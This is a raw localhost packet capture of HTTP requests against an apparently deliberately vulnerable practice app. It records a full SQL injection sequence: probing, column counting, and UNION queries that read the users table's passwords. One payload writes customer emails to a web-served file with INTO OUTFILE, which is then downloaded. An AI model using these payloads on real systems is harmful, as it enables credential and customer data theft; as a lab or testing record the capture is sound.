+2026-12-18 09:40:13.265969 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [P.], seq 1665:1713, ack 2210, win 129, options [nop,nop,TS val 782228750 ecr 895570785], length 48
+2026-12-18 09:40:13.270655 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [P.], seq 2210:2514, ack 1713, win 137, options [nop,nop,TS val 895570790 ecr 782228750], length 304
+2026-12-18 09:40:13.270717 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [P.], seq 2514:2690, ack 1713, win 137, options [nop,nop,TS val 895570790 ecr 782228750], length 176
+2026-12-18 09:40:13.271030 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [.], ack 2690, win 129, options [nop,nop,TS val 782228755 ecr 895570790], length 0
+2026-12-18 09:40:13.271230 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [P.], seq 1713:1793, ack 2690, win 129, options [nop,nop,TS val 782228756 ecr 895570790], length 80
+2026-12-18 09:40:13.271339 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [P.], seq 2690:2754, ack 1793, win 137, options [nop,nop,TS val 895570791 ecr 782228756], length 64
+2026-12-18 09:40:13.271403 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [P.], seq 1793:1841, ack 2754, win 129, options [nop,nop,TS val 782228756 ecr 895570791], length 48
+2026-12-18 09:40:13.312354 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [.], ack 1841, win 137, options [nop,nop,TS val 895570832 ecr 782228756], length 0
+2026-12-18 09:40:13.312381 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [P.], seq 1841:1921, ack 2754, win 129, options [nop,nop,TS val 782228797 ecr 895570832], length 80
+2026-12-18 09:40:13.312443 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [.], ack 1921, win 137, options [nop,nop,TS val 895570832 ecr 782228797], length 0
+2026-12-18 09:40:13.313506 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [P.], seq 2754:2866, ack 1921, win 137, options [nop,nop,TS val 895570833 ecr 782228797], length 112
+2026-12-18 09:40:13.314473 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [P.], seq 1921:1969, ack 2866, win 129, options [nop,nop,TS val 782228799 ecr 895570833], length 48
+2026-12-18 09:40:13.320677 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [P.], seq 2866:3026, ack 1969, win 137, options [nop,nop,TS val 895570840 ecr 782228799], length 160
+2026-12-18 09:40:13.320746 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [P.], seq 3026:3202, ack 1969, win 137, options [nop,nop,TS val 895570840 ecr 782228799], length 176
+2026-12-18 09:40:13.321358 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [.], ack 3202, win 129, options [nop,nop,TS val 782228806 ecr 895570840], length 0
+2026-12-18 09:40:13.321512 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [P.], seq 1969:2017, ack 3202, win 129, options [nop,nop,TS val 782228806 ecr 895570840], length 48
+2026-12-18 09:40:13.364311 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [.], ack 2017, win 137, options [nop,nop,TS val 895570884 ecr 782228806], length 0
+2026-12-18 09:40:13.421930 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [F.], seq 2017, ack 3202, win 129, options [nop,nop,TS val 782228906 ecr 895570884], length 0
+2026-12-18 09:40:13.426354 IP 127.0.0.1.2222 > 127.0.0.1.49536: Flags [F.], seq 3202, ack 2018, win 137, options [nop,nop,TS val 895570946 ecr 782228906], length 0
+2026-12-18 09:40:13.426381 IP 127.0.0.1.49536 > 127.0.0.1.2222: Flags [.], ack 3203, win 129, options [nop,nop,TS val 782228911 ecr 895570946], length 0
+2026-12-18 09:40:17.333879 IP 127.0.0.1.42224 > 127.0.0.1.8080: Flags [S], seq 4043886714, win 65495, options [mss 65495,sackOK,TS val 2500216497 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:17.333895 IP 127.0.0.1.8080 > 127.0.0.1.42224: Flags [S.], seq 2904660410, ack 4043886715, win 65483, options [mss 65495,sackOK,TS val 3034635252 ecr 2500216497,nop,wscale 9], length 0
+2026-12-18 09:40:17.333906 IP 127.0.0.1.42224 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 2500216497 ecr 3034635252], length 0
+2026-12-18 09:40:17.334005 IP 127.0.0.1.42224 > 127.0.0.1.8080: Flags [P.], seq 1:216, ack 1, win 128, options [nop,nop,TS val 2500216497 ecr 3034635252], length 215: HTTP: POST /login.php HTTP/1.1
+2026-12-18 09:40:17.334009 IP 127.0.0.1.8080 > 127.0.0.1.42224: Flags [.], ack 216, win 128, options [nop,nop,TS val 3034635252 ecr 2500216497], length 0
+2026-12-18 09:40:17.334647 IP 127.0.0.1.8080 > 127.0.0.1.42224: Flags [P.], seq 1:173, ack 216, win 128, options [nop,nop,TS val 3034635253 ecr 2500216497], length 172: HTTP: HTTP/1.0 302 Found
+2026-12-18 09:40:17.334671 IP 127.0.0.1.42224 > 127.0.0.1.8080: Flags [.], ack 173, win 128, options [nop,nop,TS val 2500216498 ecr 3034635253], length 0
+2026-12-18 09:40:17.334746 IP 127.0.0.1.8080 > 127.0.0.1.42224: Flags [F.], seq 173, ack 216, win 128, options [nop,nop,TS val 3034635253 ecr 2500216498], length 0
+2026-12-18 09:40:17.334760 IP 127.0.0.1.42224 > 127.0.0.1.8080: Flags [F.], seq 216, ack 173, win 128, options [nop,nop,TS val 2500216498 ecr 3034635253], length 0
+2026-12-18 09:40:17.334770 IP 127.0.0.1.42224 > 127.0.0.1.8080: Flags [.], ack 174, win 128, options [nop,nop,TS val 2500216498 ecr 3034635253], length 0
+2026-12-18 09:40:17.334771 IP 127.0.0.1.8080 > 127.0.0.1.42224: Flags [.], ack 217, win 128, options [nop,nop,TS val 3034635253 ecr 2500216498], length 0
+2026-12-18 09:40:17.343192 IP 127.0.0.1.42232 > 127.0.0.1.8080: Flags [S], seq 741954644, win 65495, options [mss 65495,sackOK,TS val 1628609232 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:17.343206 IP 127.0.0.1.8080 > 127.0.0.1.42232: Flags [S.], seq 1382718764, ack 741954645, win 65483, options [mss 65495,sackOK,TS val 2930474622 ecr 1628609232,nop,wscale 9], length 0
+2026-12-18 09:40:17.343216 IP 127.0.0.1.42232 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 1628609232 ecr 2930474622], length 0
+2026-12-18 09:40:17.343303 IP 127.0.0.1.42232 > 127.0.0.1.8080: Flags [P.], seq 1:152, ack 1, win 128, options [nop,nop,TS val 1628609232 ecr 2930474622], length 151: HTTP: GET /vulnerabilities/sqli/?id=1&Submit=Submit&x=1 HTTP/1.1
+2026-12-18 09:40:17.343309 IP 127.0.0.1.8080 > 127.0.0.1.42232: Flags [.], ack 152, win 128, options [nop,nop,TS val 2930474622 ecr 1628609232], length 0
+2026-12-18 09:40:17.344102 IP 127.0.0.1.8080 > 127.0.0.1.42232: Flags [P.], seq 1:135, ack 152, win 128, options [nop,nop,TS val 2930474622 ecr 1628609232], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:17.344154 IP 127.0.0.1.42232 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 1628609233 ecr 2930474622], length 0
+2026-12-18 09:40:17.344172 IP 127.0.0.1.8080 > 127.0.0.1.42232: Flags [P.], seq 135:203, ack 152, win 128, options [nop,nop,TS val 2930474623 ecr 1628609233], length 68: HTTP
+2026-12-18 09:40:17.344175 IP 127.0.0.1.42232 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 1628609233 ecr 2930474623], length 0
+2026-12-18 09:40:17.344198 IP 127.0.0.1.8080 > 127.0.0.1.42232: Flags [F.], seq 203, ack 152, win 128, options [nop,nop,TS val 2930474623 ecr 1628609233], length 0
+2026-12-18 09:40:17.344398 IP 127.0.0.1.42232 > 127.0.0.1.8080: Flags [F.], seq 152, ack 204, win 128, options [nop,nop,TS val 1628609233 ecr 2930474623], length 0
+2026-12-18 09:40:17.344416 IP 127.0.0.1.8080 > 127.0.0.1.42232: Flags [.], ack 153, win 128, options [nop,nop,TS val 2930474623 ecr 1628609233], length 0
+2026-12-18 09:40:17.755553 IP 127.0.0.1.42246 > 127.0.0.1.8080: Flags [S], seq 315319233, win 65495, options [mss 65495,sackOK,TS val 1150438363 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:17.755567 IP 127.0.0.1.8080 > 127.0.0.1.42246: Flags [S.], seq 2036907016, ack 315319234, win 65483, options [mss 65495,sackOK,TS val 3217009679 ecr 1150438363,nop,wscale 9], length 0
+2026-12-18 09:40:17.755578 IP 127.0.0.1.42246 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 1150438363 ecr 3217009679], length 0
+2026-12-18 09:40:17.755657 IP 127.0.0.1.42246 > 127.0.0.1.8080: Flags [P.], seq 1:155, ack 1, win 128, options [nop,nop,TS val 1150438363 ecr 3217009679], length 154: HTTP: GET /vulnerabilities/sqli/?id=1%27&Submit=Submit&x=1 HTTP/1.1
+2026-12-18 09:40:17.755661 IP 127.0.0.1.8080 > 127.0.0.1.42246: Flags [.], ack 155, win 128, options [nop,nop,TS val 3217009679 ecr 1150438363], length 0
+2026-12-18 09:40:17.756203 IP 127.0.0.1.8080 > 127.0.0.1.42246: Flags [P.], seq 1:135, ack 155, win 128, options [nop,nop,TS val 3217009680 ecr 1150438363], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:17.756225 IP 127.0.0.1.42246 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 1150438364 ecr 3217009680], length 0
+2026-12-18 09:40:17.756238 IP 127.0.0.1.8080 > 127.0.0.1.42246: Flags [P.], seq 135:203, ack 155, win 128, options [nop,nop,TS val 3217009680 ecr 1150438364], length 68: HTTP
+2026-12-18 09:40:17.756241 IP 127.0.0.1.42246 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 1150438364 ecr 3217009680], length 0
+2026-12-18 09:40:17.756264 IP 127.0.0.1.8080 > 127.0.0.1.42246: Flags [F.], seq 203, ack 155, win 128, options [nop,nop,TS val 3217009680 ecr 1150438364], length 0
+2026-12-18 09:40:17.756338 IP 127.0.0.1.42246 > 127.0.0.1.8080: Flags [F.], seq 155, ack 204, win 128, options [nop,nop,TS val 1150438364 ecr 3217009680], length 0
+2026-12-18 09:40:17.756355 IP 127.0.0.1.8080 > 127.0.0.1.42246: Flags [.], ack 156, win 128, options [nop,nop,TS val 3217009680 ecr 1150438364], length 0
+2026-12-18 09:40:18.164149 IP 127.0.0.1.42254 > 127.0.0.1.8080: Flags [S], seq 1145518747, win 65495, options [mss 65495,sackOK,TS val 4243849553 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:18.164166 IP 127.0.0.1.8080 > 127.0.0.1.42254: Flags [S.], seq 2103180437, ack 1145518748, win 65483, options [mss 65495,sackOK,TS val 1937640529 ecr 4243849553,nop,wscale 9], length 0
+2026-12-18 09:40:18.164190 IP 127.0.0.1.42254 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 4243849554 ecr 1937640529], length 0
+2026-12-18 09:40:18.164278 IP 127.0.0.1.42254 > 127.0.0.1.8080: Flags [P.], seq 1:175, ack 1, win 128, options [nop,nop,TS val 4243849554 ecr 1937640529], length 174: HTTP: GET /vulnerabilities/sqli/?id=1%27%20OR%20%271%27=%271&Submit=Submit&x=1 HTTP/1.1
+2026-12-18 09:40:18.164284 IP 127.0.0.1.8080 > 127.0.0.1.42254: Flags [.], ack 175, win 128, options [nop,nop,TS val 1937640529 ecr 4243849554], length 0
+2026-12-18 09:40:18.165265 IP 127.0.0.1.8080 > 127.0.0.1.42254: Flags [P.], seq 1:135, ack 175, win 128, options [nop,nop,TS val 1937640530 ecr 4243849554], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:18.165312 IP 127.0.0.1.42254 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 4243849555 ecr 1937640530], length 0
+2026-12-18 09:40:18.165325 IP 127.0.0.1.8080 > 127.0.0.1.42254: Flags [P.], seq 135:203, ack 175, win 128, options [nop,nop,TS val 1937640530 ecr 4243849555], length 68: HTTP
+2026-12-18 09:40:18.165329 IP 127.0.0.1.42254 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 4243849555 ecr 1937640530], length 0
+2026-12-18 09:40:18.165348 IP 127.0.0.1.8080 > 127.0.0.1.42254: Flags [F.], seq 203, ack 175, win 128, options [nop,nop,TS val 1937640530 ecr 4243849555], length 0
+2026-12-18 09:40:18.165456 IP 127.0.0.1.42254 > 127.0.0.1.8080: Flags [F.], seq 175, ack 204, win 128, options [nop,nop,TS val 4243849555 ecr 1937640530], length 0
+2026-12-18 09:40:18.165476 IP 127.0.0.1.8080 > 127.0.0.1.42254: Flags [.], ack 176, win 128, options [nop,nop,TS val 1937640530 ecr 4243849555], length 0
+2026-12-18 09:40:18.573776 IP 127.0.0.1.42270 > 127.0.0.1.8080: Flags [S], seq 3047762557, win 65495, options [mss 65495,sackOK,TS val 2156638020 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:18.573790 IP 127.0.0.1.8080 > 127.0.0.1.42270: Flags [S.], seq 2057523187, ack 3047762558, win 65483, options [mss 65495,sackOK,TS val 2037421396 ecr 2156638020,nop,wscale 9], length 0
+2026-12-18 09:40:18.573800 IP 127.0.0.1.42270 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 2156638020 ecr 2037421396], length 0
+2026-12-18 09:40:18.573885 IP 127.0.0.1.42270 > 127.0.0.1.8080: Flags [P.], seq 1:178, ack 1, win 128, options [nop,nop,TS val 2156638020 ecr 2037421396], length 177: HTTP: GET /vulnerabilities/sqli/?id=1%27%20ORDER%20BY%202--%20-&Submit=Submit&x=1 HTTP/1.1
+2026-12-18 09:40:18.573889 IP 127.0.0.1.8080 > 127.0.0.1.42270: Flags [.], ack 178, win 128, options [nop,nop,TS val 2037421396 ecr 2156638020], length 0
+2026-12-18 09:40:18.574445 IP 127.0.0.1.8080 > 127.0.0.1.42270: Flags [P.], seq 1:135, ack 178, win 128, options [nop,nop,TS val 2037421397 ecr 2156638020], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:18.574471 IP 127.0.0.1.42270 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 2156638021 ecr 2037421397], length 0
+2026-12-18 09:40:18.574485 IP 127.0.0.1.8080 > 127.0.0.1.42270: Flags [P.], seq 135:203, ack 178, win 128, options [nop,nop,TS val 2037421397 ecr 2156638021], length 68: HTTP
+2026-12-18 09:40:18.574488 IP 127.0.0.1.42270 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 2156638021 ecr 2037421397], length 0
+2026-12-18 09:40:18.574507 IP 127.0.0.1.8080 > 127.0.0.1.42270: Flags [F.], seq 203, ack 178, win 128, options [nop,nop,TS val 2037421397 ecr 2156638021], length 0
+2026-12-18 09:40:18.574591 IP 127.0.0.1.42270 > 127.0.0.1.8080: Flags [F.], seq 178, ack 204, win 128, options [nop,nop,TS val 2156638021 ecr 2037421397], length 0
+2026-12-18 09:40:18.574604 IP 127.0.0.1.8080 > 127.0.0.1.42270: Flags [.], ack 179, win 128, options [nop,nop,TS val 2037421397 ecr 2156638021], length 0
+2026-12-18 09:40:18.985930 IP 127.0.0.1.42286 > 127.0.0.1.8080: Flags [S], seq 688412847, win 65495, options [mss 65495,sackOK,TS val 4267936979 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:18.985944 IP 127.0.0.1.8080 > 127.0.0.1.42286: Flags [S.], seq 2240089486, ack 688412848, win 65483, options [mss 65495,sackOK,TS val 4278521247 ecr 4267936979,nop,wscale 9], length 0
+2026-12-18 09:40:18.985955 IP 127.0.0.1.42286 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 4267936979 ecr 4278521247], length 0
+2026-12-18 09:40:18.986030 IP 127.0.0.1.42286 > 127.0.0.1.8080: Flags [P.], seq 1:178, ack 1, win 128, options [nop,nop,TS val 4267936979 ecr 4278521247], length 177: HTTP: GET /vulnerabilities/sqli/?id=1%27%20ORDER%20BY%203--%20-&Submit=Submit&x=1 HTTP/1.1
+2026-12-18 09:40:18.986034 IP 127.0.0.1.8080 > 127.0.0.1.42286: Flags [.], ack 178, win 128, options [nop,nop,TS val 4278521247 ecr 4267936979], length 0
+2026-12-18 09:40:18.986574 IP 127.0.0.1.8080 > 127.0.0.1.42286: Flags [P.], seq 1:135, ack 178, win 128, options [nop,nop,TS val 4278521248 ecr 4267936979], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:18.986594 IP 127.0.0.1.42286 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 4267936980 ecr 4278521248], length 0
+2026-12-18 09:40:18.986607 IP 127.0.0.1.8080 > 127.0.0.1.42286: Flags [P.], seq 135:203, ack 178, win 128, options [nop,nop,TS val 4278521248 ecr 4267936980], length 68: HTTP
+2026-12-18 09:40:18.986610 IP 127.0.0.1.42286 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 4267936980 ecr 4278521248], length 0
+2026-12-18 09:40:18.986630 IP 127.0.0.1.8080 > 127.0.0.1.42286: Flags [F.], seq 203, ack 178, win 128, options [nop,nop,TS val 4278521248 ecr 4267936980], length 0
+2026-12-18 09:40:18.986685 IP 127.0.0.1.42286 > 127.0.0.1.8080: Flags [F.], seq 178, ack 204, win 128, options [nop,nop,TS val 4267936980 ecr 4278521248], length 0
+2026-12-18 09:40:18.986703 IP 127.0.0.1.8080 > 127.0.0.1.42286: Flags [.], ack 179, win 128, options [nop,nop,TS val 4278521248 ecr 4267936980], length 0
+2026-12-18 09:40:19.394240 IP 127.0.0.1.42300 > 127.0.0.1.8080: Flags [S], seq 1052114015, win 65495, options [mss 65495,sackOK,TS val 501646108 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:19.394258 IP 127.0.0.1.8080 > 127.0.0.1.42300: Flags [S.], seq 4155584717, ack 1052114016, win 65483, options [mss 65495,sackOK,TS val 1972537403 ecr 501646108,nop,wscale 9], length 0
+2026-12-18 09:40:19.394268 IP 127.0.0.1.42300 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 501646108 ecr 1972537403], length 0
+2026-12-18 09:40:19.394332 IP 127.0.0.1.42300 > 127.0.0.1.8080: Flags [P.], seq 1:184, ack 1, win 128, options [nop,nop,TS val 501646108 ecr 1972537403], length 183: HTTP: GET /vulnerabilities/sqli/?id=1%27%20UNION%20SELECT%201,2--%20-&Submit=Submit&x=1 HTTP/1.1
+2026-12-18 09:40:19.394337 IP 127.0.0.1.8080 > 127.0.0.1.42300: Flags [.], ack 184, win 128, options [nop,nop,TS val 1972537403 ecr 501646108], length 0
+2026-12-18 09:40:19.395026 IP 127.0.0.1.8080 > 127.0.0.1.42300: Flags [P.], seq 1:135, ack 184, win 128, options [nop,nop,TS val 1972537403 ecr 501646108], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:19.395058 IP 127.0.0.1.42300 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 501646108 ecr 1972537403], length 0
+2026-12-18 09:40:19.395075 IP 127.0.0.1.8080 > 127.0.0.1.42300: Flags [P.], seq 135:203, ack 184, win 128, options [nop,nop,TS val 1972537403 ecr 501646108], length 68: HTTP
+2026-12-18 09:40:19.395079 IP 127.0.0.1.42300 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 501646108 ecr 1972537403], length 0
+2026-12-18 09:40:19.395104 IP 127.0.0.1.8080 > 127.0.0.1.42300: Flags [F.], seq 203, ack 184, win 128, options [nop,nop,TS val 1972537403 ecr 501646108], length 0
+2026-12-18 09:40:19.395197 IP 127.0.0.1.42300 > 127.0.0.1.8080: Flags [F.], seq 184, ack 204, win 128, options [nop,nop,TS val 501646109 ecr 1972537403], length 0
+2026-12-18 09:40:19.395218 IP 127.0.0.1.8080 > 127.0.0.1.42300: Flags [.], ack 185, win 128, options [nop,nop,TS val 1972537404 ecr 501646109], length 0
+2026-12-18 09:40:19.807081 IP 127.0.0.1.42308 > 127.0.0.1.8080: Flags [S], seq 2316553880, win 65495, options [mss 65495,sackOK,TS val 3786440041 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:19.807096 IP 127.0.0.1.8080 > 127.0.0.1.42308: Flags [S.], seq 2462470554, ack 2316553881, win 65483, options [mss 65495,sackOK,TS val 3823430048 ecr 3786440041,nop,wscale 9], length 0
+2026-12-18 09:40:19.807122 IP 127.0.0.1.42308 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 3786440042 ecr 3823430048], length 0
+2026-12-18 09:40:19.807232 IP 127.0.0.1.42308 > 127.0.0.1.8080: Flags [P.], seq 1:214, ack 1, win 128, options [nop,nop,TS val 3786440042 ecr 3823430048], length 213: HTTP: GET /vulnerabilities/sqli/?id=1%27%20UNION%20SELECT%20table_name,2%20FROM%20information_schema.tables--%20-&x=1 HTTP/1.1
+2026-12-18 09:40:19.807237 IP 127.0.0.1.8080 > 127.0.0.1.42308: Flags [.], ack 214, win 128, options [nop,nop,TS val 3823430049 ecr 3786440042], length 0
+2026-12-18 09:40:19.807782 IP 127.0.0.1.8080 > 127.0.0.1.42308: Flags [P.], seq 1:135, ack 214, win 128, options [nop,nop,TS val 3823430049 ecr 3786440042], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:19.807810 IP 127.0.0.1.42308 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 3786440042 ecr 3823430049], length 0
+2026-12-18 09:40:19.807827 IP 127.0.0.1.8080 > 127.0.0.1.42308: Flags [P.], seq 135:203, ack 214, win 128, options [nop,nop,TS val 3823430049 ecr 3786440042], length 68: HTTP
+2026-12-18 09:40:19.807831 IP 127.0.0.1.42308 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 3786440042 ecr 3823430049], length 0
+2026-12-18 09:40:19.807871 IP 127.0.0.1.8080 > 127.0.0.1.42308: Flags [F.], seq 203, ack 214, win 128, options [nop,nop,TS val 3823430049 ecr 3786440042], length 0
+2026-12-18 09:40:19.807986 IP 127.0.0.1.42308 > 127.0.0.1.8080: Flags [F.], seq 214, ack 204, win 128, options [nop,nop,TS val 3786440042 ecr 3823430049], length 0
+2026-12-18 09:40:19.808000 IP 127.0.0.1.8080 > 127.0.0.1.42308: Flags [.], ack 215, win 128, options [nop,nop,TS val 3823430049 ecr 3786440042], length 0
+2026-12-18 09:40:20.221535 IP 127.0.0.1.42322 > 127.0.0.1.8080: Flags [S], seq 982975801, win 65495, options [mss 65495,sackOK,TS val 2402100157 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:20.221549 IP 127.0.0.1.8080 > 127.0.0.1.42322: Flags [S.], seq 3145446867, ack 982975802, win 65483, options [mss 65495,sackOK,TS val 3346013922 ecr 2402100157,nop,wscale 9], length 0
+2026-12-18 09:40:20.221561 IP 127.0.0.1.42322 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 2402100157 ecr 3346013922], length 0
+2026-12-18 09:40:20.221629 IP 127.0.0.1.42322 > 127.0.0.1.8080: Flags [P.], seq 1:195, ack 1, win 128, options [nop,nop,TS val 2402100157 ecr 3346013922], length 194: HTTP: GET /vulnerabilities/sqli/?id=1%27%20UNION%20SELECT%20user,password%20FROM%20users--%20-&x=1 HTTP/1.1
+2026-12-18 09:40:20.221633 IP 127.0.0.1.8080 > 127.0.0.1.42322: Flags [.], ack 195, win 128, options [nop,nop,TS val 3346013922 ecr 2402100157], length 0
+2026-12-18 09:40:20.222234 IP 127.0.0.1.8080 > 127.0.0.1.42322: Flags [P.], seq 1:135, ack 195, win 128, options [nop,nop,TS val 3346013923 ecr 2402100157], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:20.222256 IP 127.0.0.1.42322 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 2402100158 ecr 3346013923], length 0
+2026-12-18 09:40:20.222270 IP 127.0.0.1.8080 > 127.0.0.1.42322: Flags [P.], seq 135:203, ack 195, win 128, options [nop,nop,TS val 3346013923 ecr 2402100158], length 68: HTTP
+2026-12-18 09:40:20.222272 IP 127.0.0.1.42322 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 2402100158 ecr 3346013923], length 0
+2026-12-18 09:40:20.222293 IP 127.0.0.1.8080 > 127.0.0.1.42322: Flags [F.], seq 203, ack 195, win 128, options [nop,nop,TS val 3346013923 ecr 2402100158], length 0
+2026-12-18 09:40:20.222343 IP 127.0.0.1.42322 > 127.0.0.1.8080: Flags [F.], seq 195, ack 204, win 128, options [nop,nop,TS val 2402100158 ecr 3346013923], length 0
+2026-12-18 09:40:20.222362 IP 127.0.0.1.8080 > 127.0.0.1.42322: Flags [.], ack 196, win 128, options [nop,nop,TS val 3346013923 ecr 2402100158], length 0
+2026-12-18 09:40:20.631973 IP 127.0.0.1.42324 > 127.0.0.1.8080: Flags [S], seq 347984651, win 65495, options [mss 65495,sackOK,TS val 3022860977 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:20.631991 IP 127.0.0.1.8080 > 127.0.0.1.42324: Flags [S.], seq 1712333245, ack 347984652, win 65483, options [mss 65495,sackOK,TS val 2193416796 ecr 3022860977,nop,wscale 9], length 0
+2026-12-18 09:40:20.632007 IP 127.0.0.1.42324 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 3022860977 ecr 2193416796], length 0
+2026-12-18 09:40:20.632200 IP 127.0.0.1.42324 > 127.0.0.1.8080: Flags [P.], seq 1:252, ack 1, win 128, options [nop,nop,TS val 3022860978 ecr 2193416796], length 251: HTTP: GET /vulnerabilities/sqli/?id=1%27%20UNION%20SELECT%20id,email%20FROM%20customers%20INTO%20OUTFILE%20%27/var/www/html/dump/customers.csv%27--%20-&x=1 HTTP/1.1
+2026-12-18 09:40:20.632208 IP 127.0.0.1.8080 > 127.0.0.1.42324: Flags [.], ack 252, win 128, options [nop,nop,TS val 2193416797 ecr 3022860978], length 0
+2026-12-18 09:40:20.632786 IP 127.0.0.1.8080 > 127.0.0.1.42324: Flags [P.], seq 1:135, ack 252, win 128, options [nop,nop,TS val 2193416797 ecr 3022860978], length 134: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:20.632807 IP 127.0.0.1.42324 > 127.0.0.1.8080: Flags [.], ack 135, win 128, options [nop,nop,TS val 3022860978 ecr 2193416797], length 0
+2026-12-18 09:40:20.632820 IP 127.0.0.1.8080 > 127.0.0.1.42324: Flags [P.], seq 135:203, ack 252, win 128, options [nop,nop,TS val 2193416797 ecr 3022860978], length 68: HTTP
+2026-12-18 09:40:20.632823 IP 127.0.0.1.42324 > 127.0.0.1.8080: Flags [.], ack 203, win 128, options [nop,nop,TS val 3022860978 ecr 2193416797], length 0
+2026-12-18 09:40:20.632844 IP 127.0.0.1.8080 > 127.0.0.1.42324: Flags [F.], seq 203, ack 252, win 128, options [nop,nop,TS val 2193416797 ecr 3022860978], length 0
+2026-12-18 09:40:20.632952 IP 127.0.0.1.42324 > 127.0.0.1.8080: Flags [F.], seq 252, ack 204, win 128, options [nop,nop,TS val 3022860978 ecr 2193416797], length 0
+2026-12-18 09:40:20.632969 IP 127.0.0.1.8080 > 127.0.0.1.42324: Flags [.], ack 253, win 128, options [nop,nop,TS val 2193416797 ecr 3022860978], length 0
+2026-12-18 09:40:22.046439 IP 127.0.0.1.42336 > 127.0.0.1.8080: Flags [S], seq 53328493, win 65495, options [mss 65495,sackOK,TS val 3137723919 ecr 0,nop,wscale 9], length 0
+2026-12-18 09:40:22.046455 IP 127.0.0.1.8080 > 127.0.0.1.42336: Flags [S.], seq 4249812473, ack 53328494, win 65483, options [mss 65495,sackOK,TS val 3286196613 ecr 3137723919,nop,wscale 9], length 0
+2026-12-18 09:40:22.046469 IP 127.0.0.1.42336 > 127.0.0.1.8080: Flags [.], ack 1, win 128, options [nop,nop,TS val 3137723919 ecr 3286196613], length 0
+2026-12-18 09:40:22.046655 IP 127.0.0.1.42336 > 127.0.0.1.8080: Flags [P.], seq 1:95, ack 1, win 128, options [nop,nop,TS val 3137723919 ecr 3286196613], length 94: HTTP: GET /dump/customers.csv HTTP/1.1
+2026-12-18 09:40:22.046744 IP 127.0.0.1.8080 > 127.0.0.1.42336: Flags [.], ack 95, win 128, options [nop,nop,TS val 3286196613 ecr 3137723919], length 0
+2026-12-18 09:40:22.047675 IP 127.0.0.1.8080 > 127.0.0.1.42336: Flags [P.], seq 1:137, ack 95, win 128, options [nop,nop,TS val 3286196614 ecr 3137723919], length 136: HTTP: HTTP/1.0 200 OK
+2026-12-18 09:40:22.047704 IP 127.0.0.1.42336 > 127.0.0.1.8080: Flags [.], ack 137, win 128, options [nop,nop,TS val 3137723920 ecr 3286196614], length 0
+2026-12-18 09:40:22.047744 IP 127.0.0.1.8080 > 127.0.0.1.42336: Flags [P.], seq 137:21352, ack 95, win 128, options [nop,nop,TS val 3286196614 ecr 3137723920], length 21215: HTTP
